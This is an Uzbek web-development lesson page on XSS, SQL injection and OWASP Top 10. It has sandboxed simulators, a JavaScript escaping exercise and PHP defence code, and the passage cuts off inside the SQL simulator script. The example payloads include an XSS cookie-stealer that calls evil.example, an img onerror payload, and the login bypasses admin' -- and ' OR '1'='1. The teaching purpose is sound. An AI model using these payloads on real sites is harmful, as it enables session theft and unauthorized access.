@@ -1,0 +1,1007 @@
+<!--meta
+{
+  "lead": "Siz yozgan sayt ishlayapti — endi uni <b>himoya qilish</b> va <b>topiladigan</b> qilish navbati. Bitta izoh maydoni orqali butun saytni «o‘g‘irlash», bitta qo‘shtirnoq bilan parolsiz admin bo‘lish, begona saytdan pul o‘tkazish — bular ertak emas, eng ko‘p uchraydigan hujumlar. Bu darsda XSS, SQL injection va CSRF hujumlarini xavfsiz simulyatorlarda «o‘zingiz» bajarib ko‘rasiz, HTTPS qulfining ichiga qaraysiz, Google va Telegram saytingizni qanday «ko‘rishini» sozlaysiz va veb-xizmatlarning umumiy tili — JSON va XML bilan ishlaysiz.",
+  "goals": [
+    "XSS, SQL injection va CSRF hujumlarining mexanizmini tushuntira olasiz va har biriga qarshi himoya usulini (htmlspecialchars, prepared statement, CSRF token, SameSite) qo‘llay olasiz",
+    "foydalanuvchi matnini HTML’ga xavfsiz chiqaruvchi funksiyani JavaScript’da yoza olasiz",
+    "HTTPS va TLS qanday qilib maxfiylik, yaxlitlik va haqiqiylikni ta’minlashini, sertifikat va CA zanjiri vazifasini izohlay olasiz",
+    "sahifa uchun title, meta description, canonical va Open Graph teglarini to‘g‘ri yoza olasiz",
+    "sitemap.xml va robots.txt fayllarini tuzib, ularning SEO’dagi o‘rnini tushuntira olasiz",
+    "JSON va XML formatlarini taqqoslay olasiz, ularni JavaScript’da o‘qib (JSON.parse, DOMParser) sahifaga chiqara olasiz"
+  ],
+  "z": "Himoyala va topiladigan qil",
+  "pyto": "Bugungi dars qoidasi: <b>foydalanuvchidan kelgan har qanday ma’lumot — dushman, toki tekshirilmaguncha</b>. Simulyatorlardagi hujumlarni bemalol sinang — ular sahifa ichida yopiq «qum qutisi»da ishlaydi. Lekin haqiqiy saytlarda ruxsatsiz sinash qonunbuzarlik ekanini unutmang!"
+}
+-->
+<div class="hook"><b class="q">Bitta qo‘shtirnoq butun universitet bazasini ochib bera oladimi?</b><p>Tasavvur qiling: talaba portalining kirish oynasiga login o‘rniga <code>admin' -- </code> deb yozasiz va… parolsiz administrator bo‘lib qolasiz. Yoki blogdagi oddiy izoh maydoniga yozilgan bir qator kod har bir mehmonning sessiyasini hujumchiga yuboradi. Bunday xatolar katta kompaniyalarda ham uchragan. Yaxshi xabar: ularning deyarli barchasidan <b>bir nechta oddiy qoida</b> himoya qiladi. Bugun avval «hujumchi», keyin «himoyachi» bo‘lasiz — so‘ng saytingizni Google va Telegram uchun chiroyli «vitrina»ga aylantirasiz.</p></div>
+
+<section class="sec" data-toc="Tayanch iboralar" data-sub="Lugʻat">
+  <h2>Tayanch iboralar</h2>
+  <p class="lead-p">Avval atamaning ma’nosini o‘zingiz eslab ko‘ring, keyin kartani bosib tekshiring.</p>
+  <div class="w-flip" data-title="10 ta asosiy atama"><script type="application/json">
+  [
+   {"t":"Zaiflik (vulnerability)","d":"Dasturdagi xato yoki kamchilik bo‘lib, undan foydalanib hujumchi ruxsatsiz amal bajara oladi: ma’lumot o‘g‘irlash, o‘zgartirish, o‘chirish."},
+   {"t":"XSS (Cross-Site Scripting)","d":"Saytga hujumchining JavaScript kodi «kiritilib», boshqa foydalanuvchilar brauzerida bajarilishi. Sabab — foydalanuvchi matni HTML’ga qochirilmasdan chiqarilgan."},
+   {"t":"SQL injection (SQL in’yeksiya)","d":"Foydalanuvchi kiritgan matn SQL so‘rov matniga yopishtirilib, so‘rov mantiqini o‘zgartirib yuborishi. Himoya — tayyorlangan so‘rovlar (prepared statements)."},
+   {"t":"CSRF (Cross-Site Request Forgery)","d":"Begona sayt foydalanuvchi brauzeri orqali, uning cookie’si bilan, u bilmagan holda boshqa saytga so‘rov yuborishi (masalan, pul o‘tkazish)."},
+   {"t":"Prepared statement","d":"So‘rov shabloni (<code>WHERE login = ?</code>) va ma’lumot alohida yuboriladigan SQL so‘rov. Ma’lumot hech qachon kod sifatida talqin qilinmaydi."},
+   {"t":"HTTPS","d":"HTTP + TLS: brauzer va server orasidagi trafik shifrlangan, yaxlitligi tekshirilgan va server haqiqiyligi sertifikat bilan tasdiqlangan. Standart port — 443."},
+   {"t":"SSL/TLS sertifikati","d":"Domen nomi va ochiq kalitni bog‘lovchi, sertifikatlash markazi (CA) raqamli imzosi bilan tasdiqlangan elektron hujjat."},
+   {"t":"Meta teglar","d":"<code>&lt;head&gt;</code> ichidagi sahifa haqidagi ma’lumotlar: kodlash, viewport, tavsif (description), robots, Open Graph (og:*) va boshqalar."},
+   {"t":"Sayt xaritasi (sitemap.xml)","d":"Qidiruv tizimlariga saytdagi muhim sahifalar ro‘yxatini (va oxirgi o‘zgarish sanasini) beruvchi XML fayl."},
+   {"t":"JSON","d":"JavaScript Object Notation — kalit-qiymat juftliklari va massivlardan iborat yengil matnli ma’lumot almashish formati. Zamonaviy API’larning asosiy tili."}
+  ]
+  </script></div>
+</section>
+
+<section class="sec" data-toc="XSS, SQLi, CSRF" data-sub="15.1-mavzu">
+  <h2>Umumiy zaifliklar (XSS, SQL injection, CSRF)</h2>
+  <p class="lead-p">Xakerlik filmlardagidek «yashil raqamlar yomg‘iri» emas. Ko‘pincha bu — dasturchi <b>ishonib qo‘ygan</b> joyga g‘ayrioddiy matn yuborish. Shuning uchun veb-xavfsizlikning birinchi qoidasi: <b>kiritishni tekshir, chiqarishni qochir (escape)</b>.</p>
+
+  <div class="callout def"><span class="ct">Ta’rif</span><p><strong>OWASP</strong> (Open Worldwide Application Security Project) — veb-ilovalar xavfsizligi bo‘yicha xalqaro ochiq hamjamiyat. Uning <strong>OWASP Top 10</strong> ro‘yxati eng xavfli va keng tarqalgan zaiflik turlarini jamlaydi va dasturchilar uchun «majburiy minimum» hisoblanadi.</p></div>
+
+  <div class="table-wrap"><div class="cap">15.1-jadval. OWASP Top 10 (2021-yil tahriri)</div>
+  <table><thead><tr><th>№</th><th>Toifa</th><th>Qisqacha ma’nosi</th></tr></thead><tbody>
+    <tr><td>A01</td><td>Broken Access Control</td><td>Ruxsat nazorati buzilgan: talaba URL’ni o‘zgartirib boshqa talabaning baholarini ko‘radi</td></tr>
+    <tr><td>A02</td><td>Cryptographic Failures</td><td>Shifrlash xatolari: parol ochiq saqlanadi, HTTPS yo‘q</td></tr>
+    <tr><td>A03</td><td>Injection</td><td>In’yeksiyalar: <b>SQL injection</b>, <b>XSS</b>, buyruq in’yeksiyasi</td></tr>
+    <tr><td>A04</td><td>Insecure Design</td><td>Xavfsizlik loyihalashda o‘ylanmagan (masalan, urinishlar soni cheklanmagan)</td></tr>
+    <tr><td>A05</td><td>Security Misconfiguration</td><td>Noto‘g‘ri sozlash: xato xabarlari foydalanuvchiga ko‘rinadi, standart parollar</td></tr>
+    <tr><td>A06</td><td>Vulnerable and Outdated Components</td><td>Eskirgan kutubxona, plagin, CMS versiyalari</td></tr>
+    <tr><td>A07</td><td>Identification and Authentication Failures</td><td>Autentifikatsiya xatolari: kuchsiz parol, sessiya noto‘g‘ri boshqariladi</td></tr>
+    <tr><td>A08</td><td>Software and Data Integrity Failures</td><td>Yangilanish va ma’lumot yaxlitligi tekshirilmaydi</td></tr>
+    <tr><td>A09</td><td>Security Logging and Monitoring Failures</td><td>Hujum qayd etilmaydi va sezilmaydi</td></tr>
+    <tr><td>A10</td><td>Server-Side Request Forgery (SSRF)</td><td>Server hujumchi ko‘rsatgan ichki manzilga so‘rov yuboradi</td></tr>
+  </tbody></table></div>
+  <p>Bugun eng «klassik» uchtasini chuqur ko‘ramiz: <b>XSS</b> va <b>SQL injection</b> (ikkalasi ham A03 — Injection toifasida) hamda <b>CSRF</b>. 14-ma’ruzada xavfsizlik asoslari (validatsiya, <code>password_hash()</code>, xato xabarlarini yashirish) bilan tanishgansiz — endi hujumlarning o‘zini «ichidan» ko‘ramiz.</p>
+
+  <h3>1. XSS — begona skript sizning sahifangizda</h3>
+  <p>Blogda izoh qoldirish formasi bor. PHP kod izohni bazadan olib, to‘g‘ridan-to‘g‘ri chiqaradi: <code>echo "&lt;p&gt;$izoh&lt;/p&gt;";</code>. Oddiy foydalanuvchi «Zo‘r maqola!» deb yozadi. Hujumchi esa izoh o‘rniga HTML va JavaScript yozadi. Brauzer matn va kodni ajrata olmaydi — u sahifadagi hamma narsani HTML sifatida o‘qiydi va skriptni <b>har bir mehmon</b> brauzerida bajaradi.</p>
+  <div class="grid c3">
+    <div class="feature"><div class="ic">💾</div><h4>Saqlanadigan (stored)</h4><p>Zararli kod bazaga yoziladi (izoh, profil nomi) va sahifani ochgan har bir kishiga yetkaziladi. Eng xavflisi.</p></div>
+    <div class="feature"><div class="ic">🔁</div><h4>Aks etuvchi (reflected)</h4><p>Kod URL parametrida keladi va sahifada «aks etadi»: <code>search.php?q=&lt;script&gt;…</code>. Qurbon havolani bosishi kerak.</p></div>
+    <div class="feature"><div class="ic">🧬</div><h4>DOM-based</h4><p>Server aybsiz — mijoz JavaScript’i <code>location.hash</code> kabi qiymatni <code>innerHTML</code> ga yozib yuboradi.</p></div>
+  </div>
+  <p>Hujumchi skript bilan nima qila oladi? Sahifa nomidan istalgan amal: sessiya cookie’sini (agar <code>HttpOnly</code> bo‘lmasa) o‘g‘irlash, soxta «parolni qayta kiriting» oynasini chiqarish, foydalanuvchi nomidan xabar yuborish. Quyidagi qum qutisida sinab ko‘ring — bu yerda hech narsa haqiqatan bajarilmaydi, simulyator faqat <b>nima bo‘lishini</b> ko‘rsatadi.</p>
+
+  <div class="card" id="m15-xss">
+    <style>
+      #m15-xss .m15-bw{border:1px solid var(--line-2);border-radius:14px;overflow:hidden;background:var(--bg-2)}
+      #m15-xss .m15-bar{display:flex;align-items:center;gap:8px;padding:8px 12px;background:var(--surface-2);font:13px var(--f-mono);color:var(--text-2)}
+      #m15-xss .m15-bar i{width:10px;height:10px;border-radius:50%;background:#FF5F57;display:inline-block}
+      #m15-xss .m15-bar i:nth-child(2){background:#FEBC2E}#m15-xss .m15-bar i:nth-child(3){background:#28C840}
+      #m15-xss .m15-url{flex:1;background:var(--surface);border-radius:8px;padding:3px 10px;border:1px solid var(--line)}
+      #m15-xss .m15-page{padding:12px 14px}
+      #m15-xss textarea{width:100%;min-height:58px;font:14px var(--f-mono);border-radius:10px;border:1px solid var(--line-2);background:var(--surface);color:var(--text);padding:8px;box-sizing:border-box}
+      #m15-xss .m15-c{margin:8px 0;padding:9px 12px;border-radius:10px;background:var(--surface);border:1px solid var(--line)}
+      #m15-xss .m15-c b{color:var(--accent)}
+      #m15-xss .m15-evil{background:rgba(220,38,38,.12);border:1px dashed #DC2626;border-radius:6px;padding:0 4px;font-family:var(--f-mono);color:var(--bad)}
+      #m15-xss .m15-src{font:12.5px var(--f-mono);white-space:pre-wrap;word-break:break-all;background:var(--code-bg);color:#CFE3FF;padding:8px 10px;border-radius:8px;margin-top:6px}
+      #m15-xss .m15-log{margin-top:10px;padding:10px 12px;border-radius:12px;font-size:.93rem}
+      #m15-xss .m15-log.bad{background:rgba(220,38,38,.1);border:1px solid rgba(220,38,38,.5)}
+      #m15-xss .m15-log.ok{background:rgba(5,150,105,.1);border:1px solid rgba(5,150,105,.5)}
+      #m15-xss label{display:inline-flex;gap:6px;align-items:center;cursor:pointer}
+    </style>
+    <h4 style="margin-top:0">🧪 Izohlar devori — XSS qum qutisi</h4>
+    <div class="row" style="flex-wrap:wrap;gap:6px;margin-bottom:8px">
+      <button class="btn sm m15-p" type="button" data-v="Zo‘r maqola, rahmat! 👍">Oddiy izoh</button>
+      <button class="btn sm m15-p" type="button" data-v="&lt;b&gt;Juda&lt;/b&gt; foydali!">Qalin matn</button>
+      <button class="btn sm m15-p" type="button" data-v="&lt;script&gt;fetch('https://evil.example/?c='+document.cookie)&lt;/script&gt;">☠ Cookie o‘g‘risi</button>
+      <button class="btn sm m15-p" type="button" data-v="&lt;img src=x onerror=&quot;alert('Siz xakerlandingiz')&quot;&gt;">☠ img onerror</button>
+    </div>
+    <textarea class="m15-in" aria-label="Izoh matni">Zo‘r maqola, rahmat! 👍</textarea>
+    <div class="row" style="margin:8px 0;flex-wrap:wrap;gap:12px">
+      <label><input type="checkbox" class="m15-esc"> <code>htmlspecialchars()</code> bilan chiqarish</label>
+      <button class="btn sm primary m15-post" type="button">Izohni joylash</button>
+      <button class="btn sm m15-clr" type="button">Devorni tozalash</button>
+    </div>
+    <div class="m15-bw"><div class="m15-bar"><i></i><i></i><i></i><span class="m15-url">https://blog.univer.uz/maqola/42</span></div>
+      <div class="m15-page"><b>Izohlar</b><div class="m15-wall"></div></div></div>
+    <div class="m15-log ok">Izoh yozing va «Izohni joylash» tugmasini bosing. Keyin ☠ tugmalarni sinang — avval himoyasiz, so‘ng himoyani yoqib.</div>
+  </div>
+  <script>
+  (function(){
+    var w=document.getElementById('m15-xss'); if(!w) return;
+    var ta=w.querySelector('.m15-in'), esc=w.querySelector('.m15-esc'), wall=w.querySelector('.m15-wall'), log=w.querySelector('.m15-log');
+    function hs(s){return s.replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;').replace(/"/g,'&quot;').replace(/'/g,'&#039;');}
+    var XAVF=/<\s*script|\bon[a-z]+\s*=|javascript\s*:|<\s*iframe/i;
+    w.querySelectorAll('.m15-p').forEach(function(b){b.addEventListener('click',function(){ta.value=b.getAttribute('data-v');});});
+    w.querySelector('.m15-clr').addEventListener('click',function(){wall.innerHTML='';log.className='m15-log ok';log.textContent='Devor tozalandi.';});
+    w.querySelector('.m15-post').addEventListener('click',function(){
+      var v=ta.value, c=document.createElement('div'); c.className='m15-c';
+      var who=document.createElement('b'); who.textContent=(esc.checked?'Mehmon':'Mehmon')+': '; c.appendChild(who);
+      var src=document.createElement('div'); src.className='m15-src';
+      if(esc.checked){
+        var t=document.createElement('span'); t.textContent=v; c.appendChild(t);
+        src.textContent='HTML manbada: <p>'+hs(v)+'</p>';
+        log.className='m15-log ok';
+        log.innerHTML=XAVF.test(v)?'✅ <b>Himoya ishladi.</b> Belgilar &amp;lt; &amp;gt; ko‘rinishiga o‘tdi — brauzer ularni <b>matn</b> sifatida ko‘rsatdi, kod bajarilmadi.':'✅ Matn xavfsiz chiqarildi. E’tibor bering: &lt;b&gt; ham endi qalin qilmaydi — u oddiy matn.';
+      } else {
+        src.textContent='HTML manbada: <p>'+v+'</p>';
+        if(XAVF.test(v)){
+          var e=document.createElement('span'); e.className='m15-evil'; e.textContent='☠ '+v; c.appendChild(e);
+          log.className='m15-log bad';
+          log.innerHTML='☠ <b>XSS!</b> Haqiqiy saytda bu kod sahifani ochgan <b>har bir mehmon</b> brauzerida bajarilardi'+(/cookie/i.test(v)?': uning cookie’si (sessiyasi) <code>evil.example</code> ga jo‘natilardi va hujumchi uning nomidan tizimga kirardi.':', masalan, soxta oyna chiqarardi yoki foydalanuvchi nomidan amal bajarardi.')+' Himoyani yoqib, qayta joylang.';
+        } else if(/<[a-z]/i.test(v)){
+          var h=document.createElement('span'); h.textContent=v.replace(/<[^>]*>/g,''); h.style.fontWeight='700'; c.appendChild(h);
+          log.className='m15-log bad';
+          log.innerHTML='⚠ Teglar <b>HTML sifatida</b> talqin qilindi (matn qalin bo‘ldi). Bugun &lt;b&gt;, ertaga &lt;script&gt; — eshik ochiq!';
+        } else {
+          var p=document.createElement('span'); p.textContent=v; c.appendChild(p);
+          log.className='m15-log ok'; log.textContent='Oddiy matn — muammo yo‘q. Endi ☠ tugmalardan birini sinab ko‘ring.';
+        }
+      }
+      c.appendChild(src); wall.appendChild(c);
+    });
+  })();
+  </script>
+
+  <h3>XSS’dan himoya</h3>
+  <p>Asosiy qoida: <b>foydalanuvchi ma’lumotini HTML’ga chiqarishdan oldin qochiring (escape)</b>. PHP’da buning uchun <code>htmlspecialchars()</code> bor: u <code>&amp; &lt; &gt; " '</code> belgilarini HTML-mohiyatlarga (entity) aylantiradi.</p>
+  <pre class="code"><span class="code-cap">izoh.php — XSS’dan himoya</span><span class="tk">&lt;?php</span>
+$izoh = $_POST[<span class="ts">'izoh'</span>] ?? <span class="ts">''</span>;
+
+<span class="tc">// ✕ XAVFLI: matn HTML sifatida chiqadi</span>
+<span class="tc">// echo "&lt;p&gt;$izoh&lt;/p&gt;";</span>
+
+<span class="tc">// ✓ XAVFSIZ: maxsus belgilar qochiriladi</span>
+<span class="tb">echo</span> <span class="ts">'&lt;p&gt;'</span> . <span class="tb">htmlspecialchars</span>($izoh, ENT_QUOTES, <span class="ts">'UTF-8'</span>) . <span class="ts">'&lt;/p&gt;'</span>;
+
+<span class="tc">// Qo‘shimcha himoya qatlamlari:</span>
+<span class="tb">header</span>(<span class="ts">"Content-Security-Policy: script-src 'self'"</span>);   <span class="tc">// faqat o‘z skriptlarimiz</span>
+<span class="tb">session_set_cookie_params</span>([<span class="ts">'httponly'</span> =&gt; <span class="tk">true</span>]);       <span class="tc">// JS cookie’ni o‘qiy olmaydi</span></pre>
+  <div class="table-wrap"><div class="cap">15.2-jadval. htmlspecialchars() nimani nimaga aylantiradi</div>
+  <table><thead><tr><th>Belgi</th><th>Mohiyat (entity)</th><th>Nega xavfli?</th></tr></thead><tbody>
+    <tr><td><code>&amp;</code></td><td><code>&amp;amp;</code></td><td>boshqa mohiyatlarning boshlanishi; <b>birinchi</b> almashtiriladi</td></tr>
+    <tr><td><code>&lt;</code></td><td><code>&amp;lt;</code></td><td>teg ochadi</td></tr>
+    <tr><td><code>&gt;</code></td><td><code>&amp;gt;</code></td><td>teg yopadi</td></tr>
+    <tr><td><code>"</code></td><td><code>&amp;quot;</code></td><td>atribut qiymatidan «qochib chiqish»</td></tr>
+    <tr><td><code>'</code></td><td><code>&amp;#039;</code></td><td>bitta qo‘shtirnoqli atributdan chiqish (ENT_QUOTES bilan)</td></tr>
+  </tbody></table></div>
+  <div class="callout tip"><span class="ct">JavaScript’da ham</span><p>Mijoz tomonida foydalanuvchi matnini sahifaga qo‘yayotganda <code>innerHTML</code> emas, <code>textContent</code> ishlating — u matnni har doim matn sifatida joylaydi. Agar baribir HTML qurish kerak bo‘lsa, qiymatlarni o‘zingiz qochiring. Buni hozir mashq qilamiz.</p></div>
+
+  <div class="w-web" data-title="Mashq 1. Xavfsiz izohlar devori" data-desc="JS bo‘limida tozala(s) funksiyasini yozing: & < > &quot; ' belgilarini htmlspecialchars() kabi almashtirsin (& — birinchi!). Devorga izoh tozalangan holda qo‘shilsin." data-height="220">
+  <script type="text/plain" class="html">
+<h3>💬 Izohlar</h3>
+<input id="izoh" placeholder="Izoh yozing..." size="34">
+<button id="yubor">Yuborish</button>
+<div id="devor"></div>
+  </script>
+  <script type="text/plain" class="css">
+#devor p{background:#eef2ff;padding:6px 10px;border-radius:8px;margin:6px 0}
+  </script>
+  <script type="text/plain" class="js">
+function tozala(s) {
+  // TODO: & < > " ' belgilarini almashtiring
+  return s;
+}
+document.getElementById('yubor').addEventListener('click', function () {
+  var v = document.getElementById('izoh').value;
+  document.getElementById('devor').innerHTML += '<p>' + tozala(v) + '</p>';
+});
+  </script>
+  <script type="application/json" class="talablar">[
+   {"js":"return window.tozala('<b>')==='&lt;b&gt;'","nom":"tozala('<b>') → &lt;b&gt;"},
+   {"js":"return window.tozala('a & b')==='a &amp; b'","nom":"& → &amp;"},
+   {"js":"return window.tozala('\"x\"')==='&quot;x&quot;' && window.tozala(\"it's\")==='it&#039;s'","nom":"qo‘shtirnoqlar: &quot; va &#039;"},
+   {"js":"return window.tozala('<a href=\"x\">')==='&lt;a href=&quot;x&quot;&gt;'","nom":"& birinchi almashtirilgan (ikki marta qochirish yo‘q)"},
+   {"js":"var i=document.getElementById('izoh');i.value='<img src=x onerror=\"window.xss=1\">';document.getElementById('yubor').click();var d=document.getElementById('devor');return !d.querySelector('img') && d.textContent.indexOf('<img')>=0","nom":"Devorga <img> hujumi matn bo‘lib tushadi (teg yaratilmaydi)"}
+  ]</script>
+  </div>
+  <details class="qa"><summary>💡 Yechim (JS)</summary><pre class="code">function tozala(s) {
+  return String(s)
+    .replace(/&amp;/g, '&amp;amp;')   // birinchi!
+    .replace(/&lt;/g, '&amp;lt;')
+    .replace(/&gt;/g, '&amp;gt;')
+    .replace(/"/g, '&amp;quot;')
+    .replace(/'/g, '&amp;#039;');
+}</pre></details>
+
+  <h3>2. SQL injection — so‘rov ichiga «kod» qo‘shish</h3>
+  <p>Kirish sahifasining eng sodda (va eng xavfli!) PHP kodi shunday ko‘rinadi: foydalanuvchi kiritgan login va parol SQL matniga <b>yopishtiriladi</b>.</p>
+  <pre class="code"><span class="code-cap">login.php — ✕ XAVFLI</span>$login = $_POST[<span class="ts">'login'</span>];
+$parol = $_POST[<span class="ts">'parol'</span>];
+$sql = <span class="ts">"SELECT * FROM users WHERE login='$login' AND parol='$parol'"</span>;
+$natija = $db-&gt;<span class="tb">query</span>($sql);     <span class="tc">// foydalanuvchi matni — so‘rovning bir qismi!</span></pre>
+  <p>Agar login maydoniga qo‘shtirnoq yozilsa, u satrni <b>yopib</b> qo‘yadi va qolgan matn SQL kodi sifatida ishlaydi. Simulyatorda o‘zingiz sinang: yuqorida jonli yig‘ilayotgan so‘rovga qarang — foydalanuvchi qismi rangli.</p>
+
+  <div class="card" id="m15-sql">
+    <style>
+      #m15-sql .m15-g{display:grid;grid-template-columns:1fr 1fr;gap:10px}
+      @media (max-width:640px){#m15-sql .m15-g{grid-template-columns:1fr}}
+      #m15-sql input[type=text]{width:100%;box-sizing:border-box;font:14px var(--f-mono);padding:7px 9px;border-radius:9px;border:1px solid var(--line-2);background:var(--surface);color:var(--text)}
+      #m15-sql .m15-q{font:13.5px/1.6 var(--f-mono);background:var(--code-bg);color:#CFE3FF;padding:10px 12px;border-radius:10px;margin:10px 0;white-space:pre-wrap;word-break:break-all}
+      #m15-sql .m15-u{background:rgba(244,114,182,.28);color:#FFD6EC;border-radius:4px;padding:0 2px}
+      #m15-sql .m15-pp{color:#FDE68A}
+      #m15-sql .m15-r{padding:10px 12px;border-radius:12px;font-size:.95rem}
+      #m15-sql .m15-r.bad{background:rgba(220,38,38,.1);border:1px solid rgba(220,38,38,.5)}
+      #m15-sql .m15-r.ok{background:rgba(5,150,105,.1);border:1px solid rgba(5,150,105,.5)}
+      #m15-sql .m15-r.inf{background:var(--surface-2);border:1px solid var(--line)}
+      #m15-sql table{font-size:.85rem}
+    </style>
+    <h4 style="margin-top:0">🔐 SQL injection simulyatori: «talaba portali»ga kirish</h4>
+    <div class="row" style="flex-wrap:wrap;gap:6px;margin-bottom:8px">
+      <button class="btn sm m15-s" type="button" data-l="aziz" data-p="qwerty123">Oddiy kirish</button>
+      <button class="btn sm m15-s" type="button" data-l="aziz" data-p="12345">Noto‘g‘ri parol</button>
+      <button class="btn sm m15-s" type="button" data-l="admin' -- " data-p="nimadir">☠ admin' -- </button>
+      <button class="btn sm m15-s" type="button" data-l="' OR '1'='1" data-p="' OR '1'='1">☠ ' OR '1'='1</button>
+      <button class="btn sm m15-s" type="button" data-l="O'Brien" data-p="x">Familiyada apostrof</button>
+    </div>
+    <div class="m15-g">
+      <label>Login<br><input type="text" class="m15-l" value="aziz" autocomplete="off"></label>
+      <label>Parol<br><input type="text" class="m15-pw" value="qwerty123" autocomplete="off"></label>
+    </div>
+    <div class="row" style="margin-top:8px;gap:14px;flex-wrap:wrap"><label><input type="checkbox" class="m15-prep"> Prepared statement (tayyorlangan so‘rov)</label><button class="btn sm primary m15-go" type="button">Kirish →</button></div>
+    <div class="m15-q"></div>
+    <div class="m15-r inf">Tugmalardan birini tanlang yoki o‘zingiz yozing, keyin «Kirish» ni bosing.</div>
+    <details style="margin-top:8px"><summary>📋 users jadvali (server bazasi)</summary>
+      <div class="table-wrap"><table><thead><tr><th>id</th><th>login</th><th>parol</th><th>rol</th></tr></thead><tbody><tr><td>1</td><td>admin</td><td>S3cret!2026</td><td>administrator</td></tr><tr><td>2</td><td>aziz</td><td>qwerty123</td><td>talaba</td></tr><tr><td>3</td><td>malika</td><td>m@lika2026</td><td>talaba</td></tr></tbody></table></div>
+      <p style="font-size:.85rem;color:var(--muted)">Eslatma: parollarni ochiq saqlash ham xato (A02)! Haqiqiy bazada faqat <code>password_hash()</code> natijasi saqlanadi. Bu yerda soddalik uchun ochiq ko‘rsatilgan.</p></details>
+  </div>
+  <script>
+  (function(){
+    var w=document.getElementById('m15-sql'); if(!w) return;
+    var L=w.querySelector('.m15-l'), P=w.querySelector('.m15-pw'), pr=w.querySelector('.m15-prep'), qv=w.querySelector('.m15-q'), rv=w.querySelector('.m15-r');
+    var U=[{id:1,login:'admin',parol:'S3cret!2026',rol:'administrator'},{id:2,login:'aziz',parol:'qwerty123',rol:'talaba'},{id:3,login:'malika',parol:'m@lika2026',rol:'talaba'}];
+    function e(s){return s.replace(/&/g,'&amp;').replace(/</g,'&lt;').replace(/>/g,'&gt;');}
+    function show(){
+      var l=L.value,p=P.value;
+      if(pr.checked){ qv.innerHTML='SELECT * FROM users WHERE login = <span class="m15-pp">?</span> AND parol = <span class="m15-pp">?</span>\n<span style="color:#7C82A8">-- parametrlar alohida: </span>[<span class="m15-u">'+e(JSON.stringify(l))+'</span>, <span class="m15-u">'+e(JSON.stringify(p))+'</span>]'; }
+      else { qv.innerHTML="SELECT * FROM users WHERE login='<span class=\"m15-u\">"+e(l)+"</span>' AND parol='<span class=\"m15-u\">"+e(p)+"</span>'"; }
+    }
+    // mini SQL baholovchi: faqat WHERE sharti uchun
+    function izohKes(s){ var q=false; for(var i=0;i<s.length;i++){ var c=s[i]; if(c==="'"){ if(q&&s[i+1]==="'"){i++;continue;} q=!q; } else if(!q){ if(c==='#') return {s:s.slice(0,i),q:q,cut:true}; if(c==='-'&&s[i+1]==='-') return {s:s.slice(0,i),q:q,cut:true}; } } return {s:s,q:q,cut:false}; }
+    function tok(s){ var re=/\s*(?:('(?:[^']|'')*')|(\d+)|([A-Za-z_]+)|(=|<>|!=|\(|\)))/y, t=[], m; re.lastIndex=0; s=s.replace(/\s+$/,''); while(re.lastIndex<s.length){ m=re.exec(s); if(!m) throw 'sintaksis'; if(m[1]!=null) t.push({k:'s',v:m[1].slice(1,-1).replace(/''/g,"'")}); else if(m[2]!=null) t.push({k:'n',v:+m[2]}); else if(m[3]!=null) t.push({k:'w',v:m[3].toLowerCase()}); else t.push({k:'o',v:m[4]}); } return t; }
+    function baho(t,u){ var i=0;
+      function prim(){ var x=t[i++]; if(!x) throw 'sintaksis'; if(x.k==='s'||x.k==='n') return x.v; if(x.k==='w'){ if(x.v==='login'||x.v==='parol'||x.v==='rol') return u[x.v]; if(x.v==='id') return u.id; if(x.v==='true') return 1; throw 'nomaʼlum ustun '+x.v; } if(x.v==='('){ var r=or(); if(!t[i]||t[i].v!==')') throw 'sintaksis'; i++; return r; } throw 'sintaksis'; }
+      function num(v){ return typeof v==='number'?v:(parseFloat(v)||0); }
+      function cmp(){ var a=prim(); if(t[i]&&t[i].k==='o'&&t[i].v!=='('&&t[i].v!==')'){ var op=t[i++].v, b=prim(); var eq=(typeof a==='string'&&typeof b==='string')?a.toLowerCase()===b.toLowerCase():num(a)===num(b); return (op==='=')?(eq?1:0):(eq?0:1); } return num(a)?1:0; }
+      function and(){ var a=cmp(); while(t[i]&&t[i].k==='w'&&t[i].v==='and'){ i++; var b=cmp(); a=(a&&b)?1:0; } return a; }
+      function or(){ var a=and(); while(t[i]&&t[i].k==='w'&&t[i].v==='or'){ i++; var b=and(); a=(a||b)?1:0; } return a; }
+      var r=or(); if(i!==t.length) throw 'sintaksis'; return r; }
+    function kir(){
+      show(); var l=L.value,p=P.value;
+      if(pr.checked){
+        var u=U.filter(function(x){return x.login===l&&x.parol===p;})[0];
+        if(u){ rv.className='m15-r ok'; rv.innerHTML='✅ Xush kelibsiz, <b>'+e(u.login)+'</b> ('+u.rol+'). Login va parol to‘g‘ri.'; }
+        else { rv.className='m15-r ok'; rv.innerHTML='🛡 «Login yoki parol noto‘g‘ri». Prepared statement’da <code>'+e(l)+'</code> — shunchaki <b>matn</b>: baza aynan shunday login qidiradi, qo‘shtirnoqlar kod bo‘lib ishlamaydi.'; }
+        return;
+      }
+      var where="login='"+l+"' AND parol='"+p+"'", k=izohKes(where);
+      if(k.q){ rv.className='m15-r bad'; rv.innerHTML='💥 <b>SQL sintaksis xatosi</b> (You have an error in your SQL syntax…). Qo‘shtirnoq juftligi buzildi. Halol foydalanuvchi (masalan, O‘Brien) kira olmaydi, hujumchi esa xato matnidan baza tuzilishini bilib oladi.'; return; }
+      try{ var tk=tok(k.s); var res=U.filter(function(u){return baho(tk,u);}); }
+      catch(err){ rv.className='m15-r bad'; rv.innerHTML='💥 <b>SQL xatosi</b>: so‘rov buzildi ('+e(String(err))+').'; return; }
+      if(!res.length){ rv.className='m15-r inf'; rv.textContent='❌ Login yoki parol noto‘g‘ri (so‘rov 0 ta qator qaytardi).'; return; }
+      var u0=res[0], halol=(u0.login===l&&u0.parol===p);
+      if(halol){ rv.className='m15-r ok'; rv.innerHTML='✅ Xush kelibsiz, <b>'+e(u0.login)+'</b> ('+u0.rol+').'; }
+      else { rv.className='m15-r bad'; rv.innerHTML='☠ <b>Parolsiz kirildi!</b> So‘rov '+res.length+' ta qator qaytardi, tizim birinchisini oldi: <b>'+e(u0.login)+'</b> ('+u0.rol+').'+(k.cut?' Sabab: <code>--</code> izoh belgisi so‘rovning parol qismini «o‘chirib» tashladi.':' Sabab: <code>OR \'1\'=\'1\'</code> sharti har doim rost.')+' Endi «Prepared statement» ni yoqib, xuddi shu hujumni takrorlang.'; }
+    }
+    w.querySelectorAll('.m15-s').forEach(function(b){b.addEventListener('click',function(){L.value=b.getAttribute('data-l');P.value=b.getAttribute('data-p');show();});});
+    [L,P,pr].forEach(function(x){x.addEventListener('input',show);x.addEventListener('change',show);});
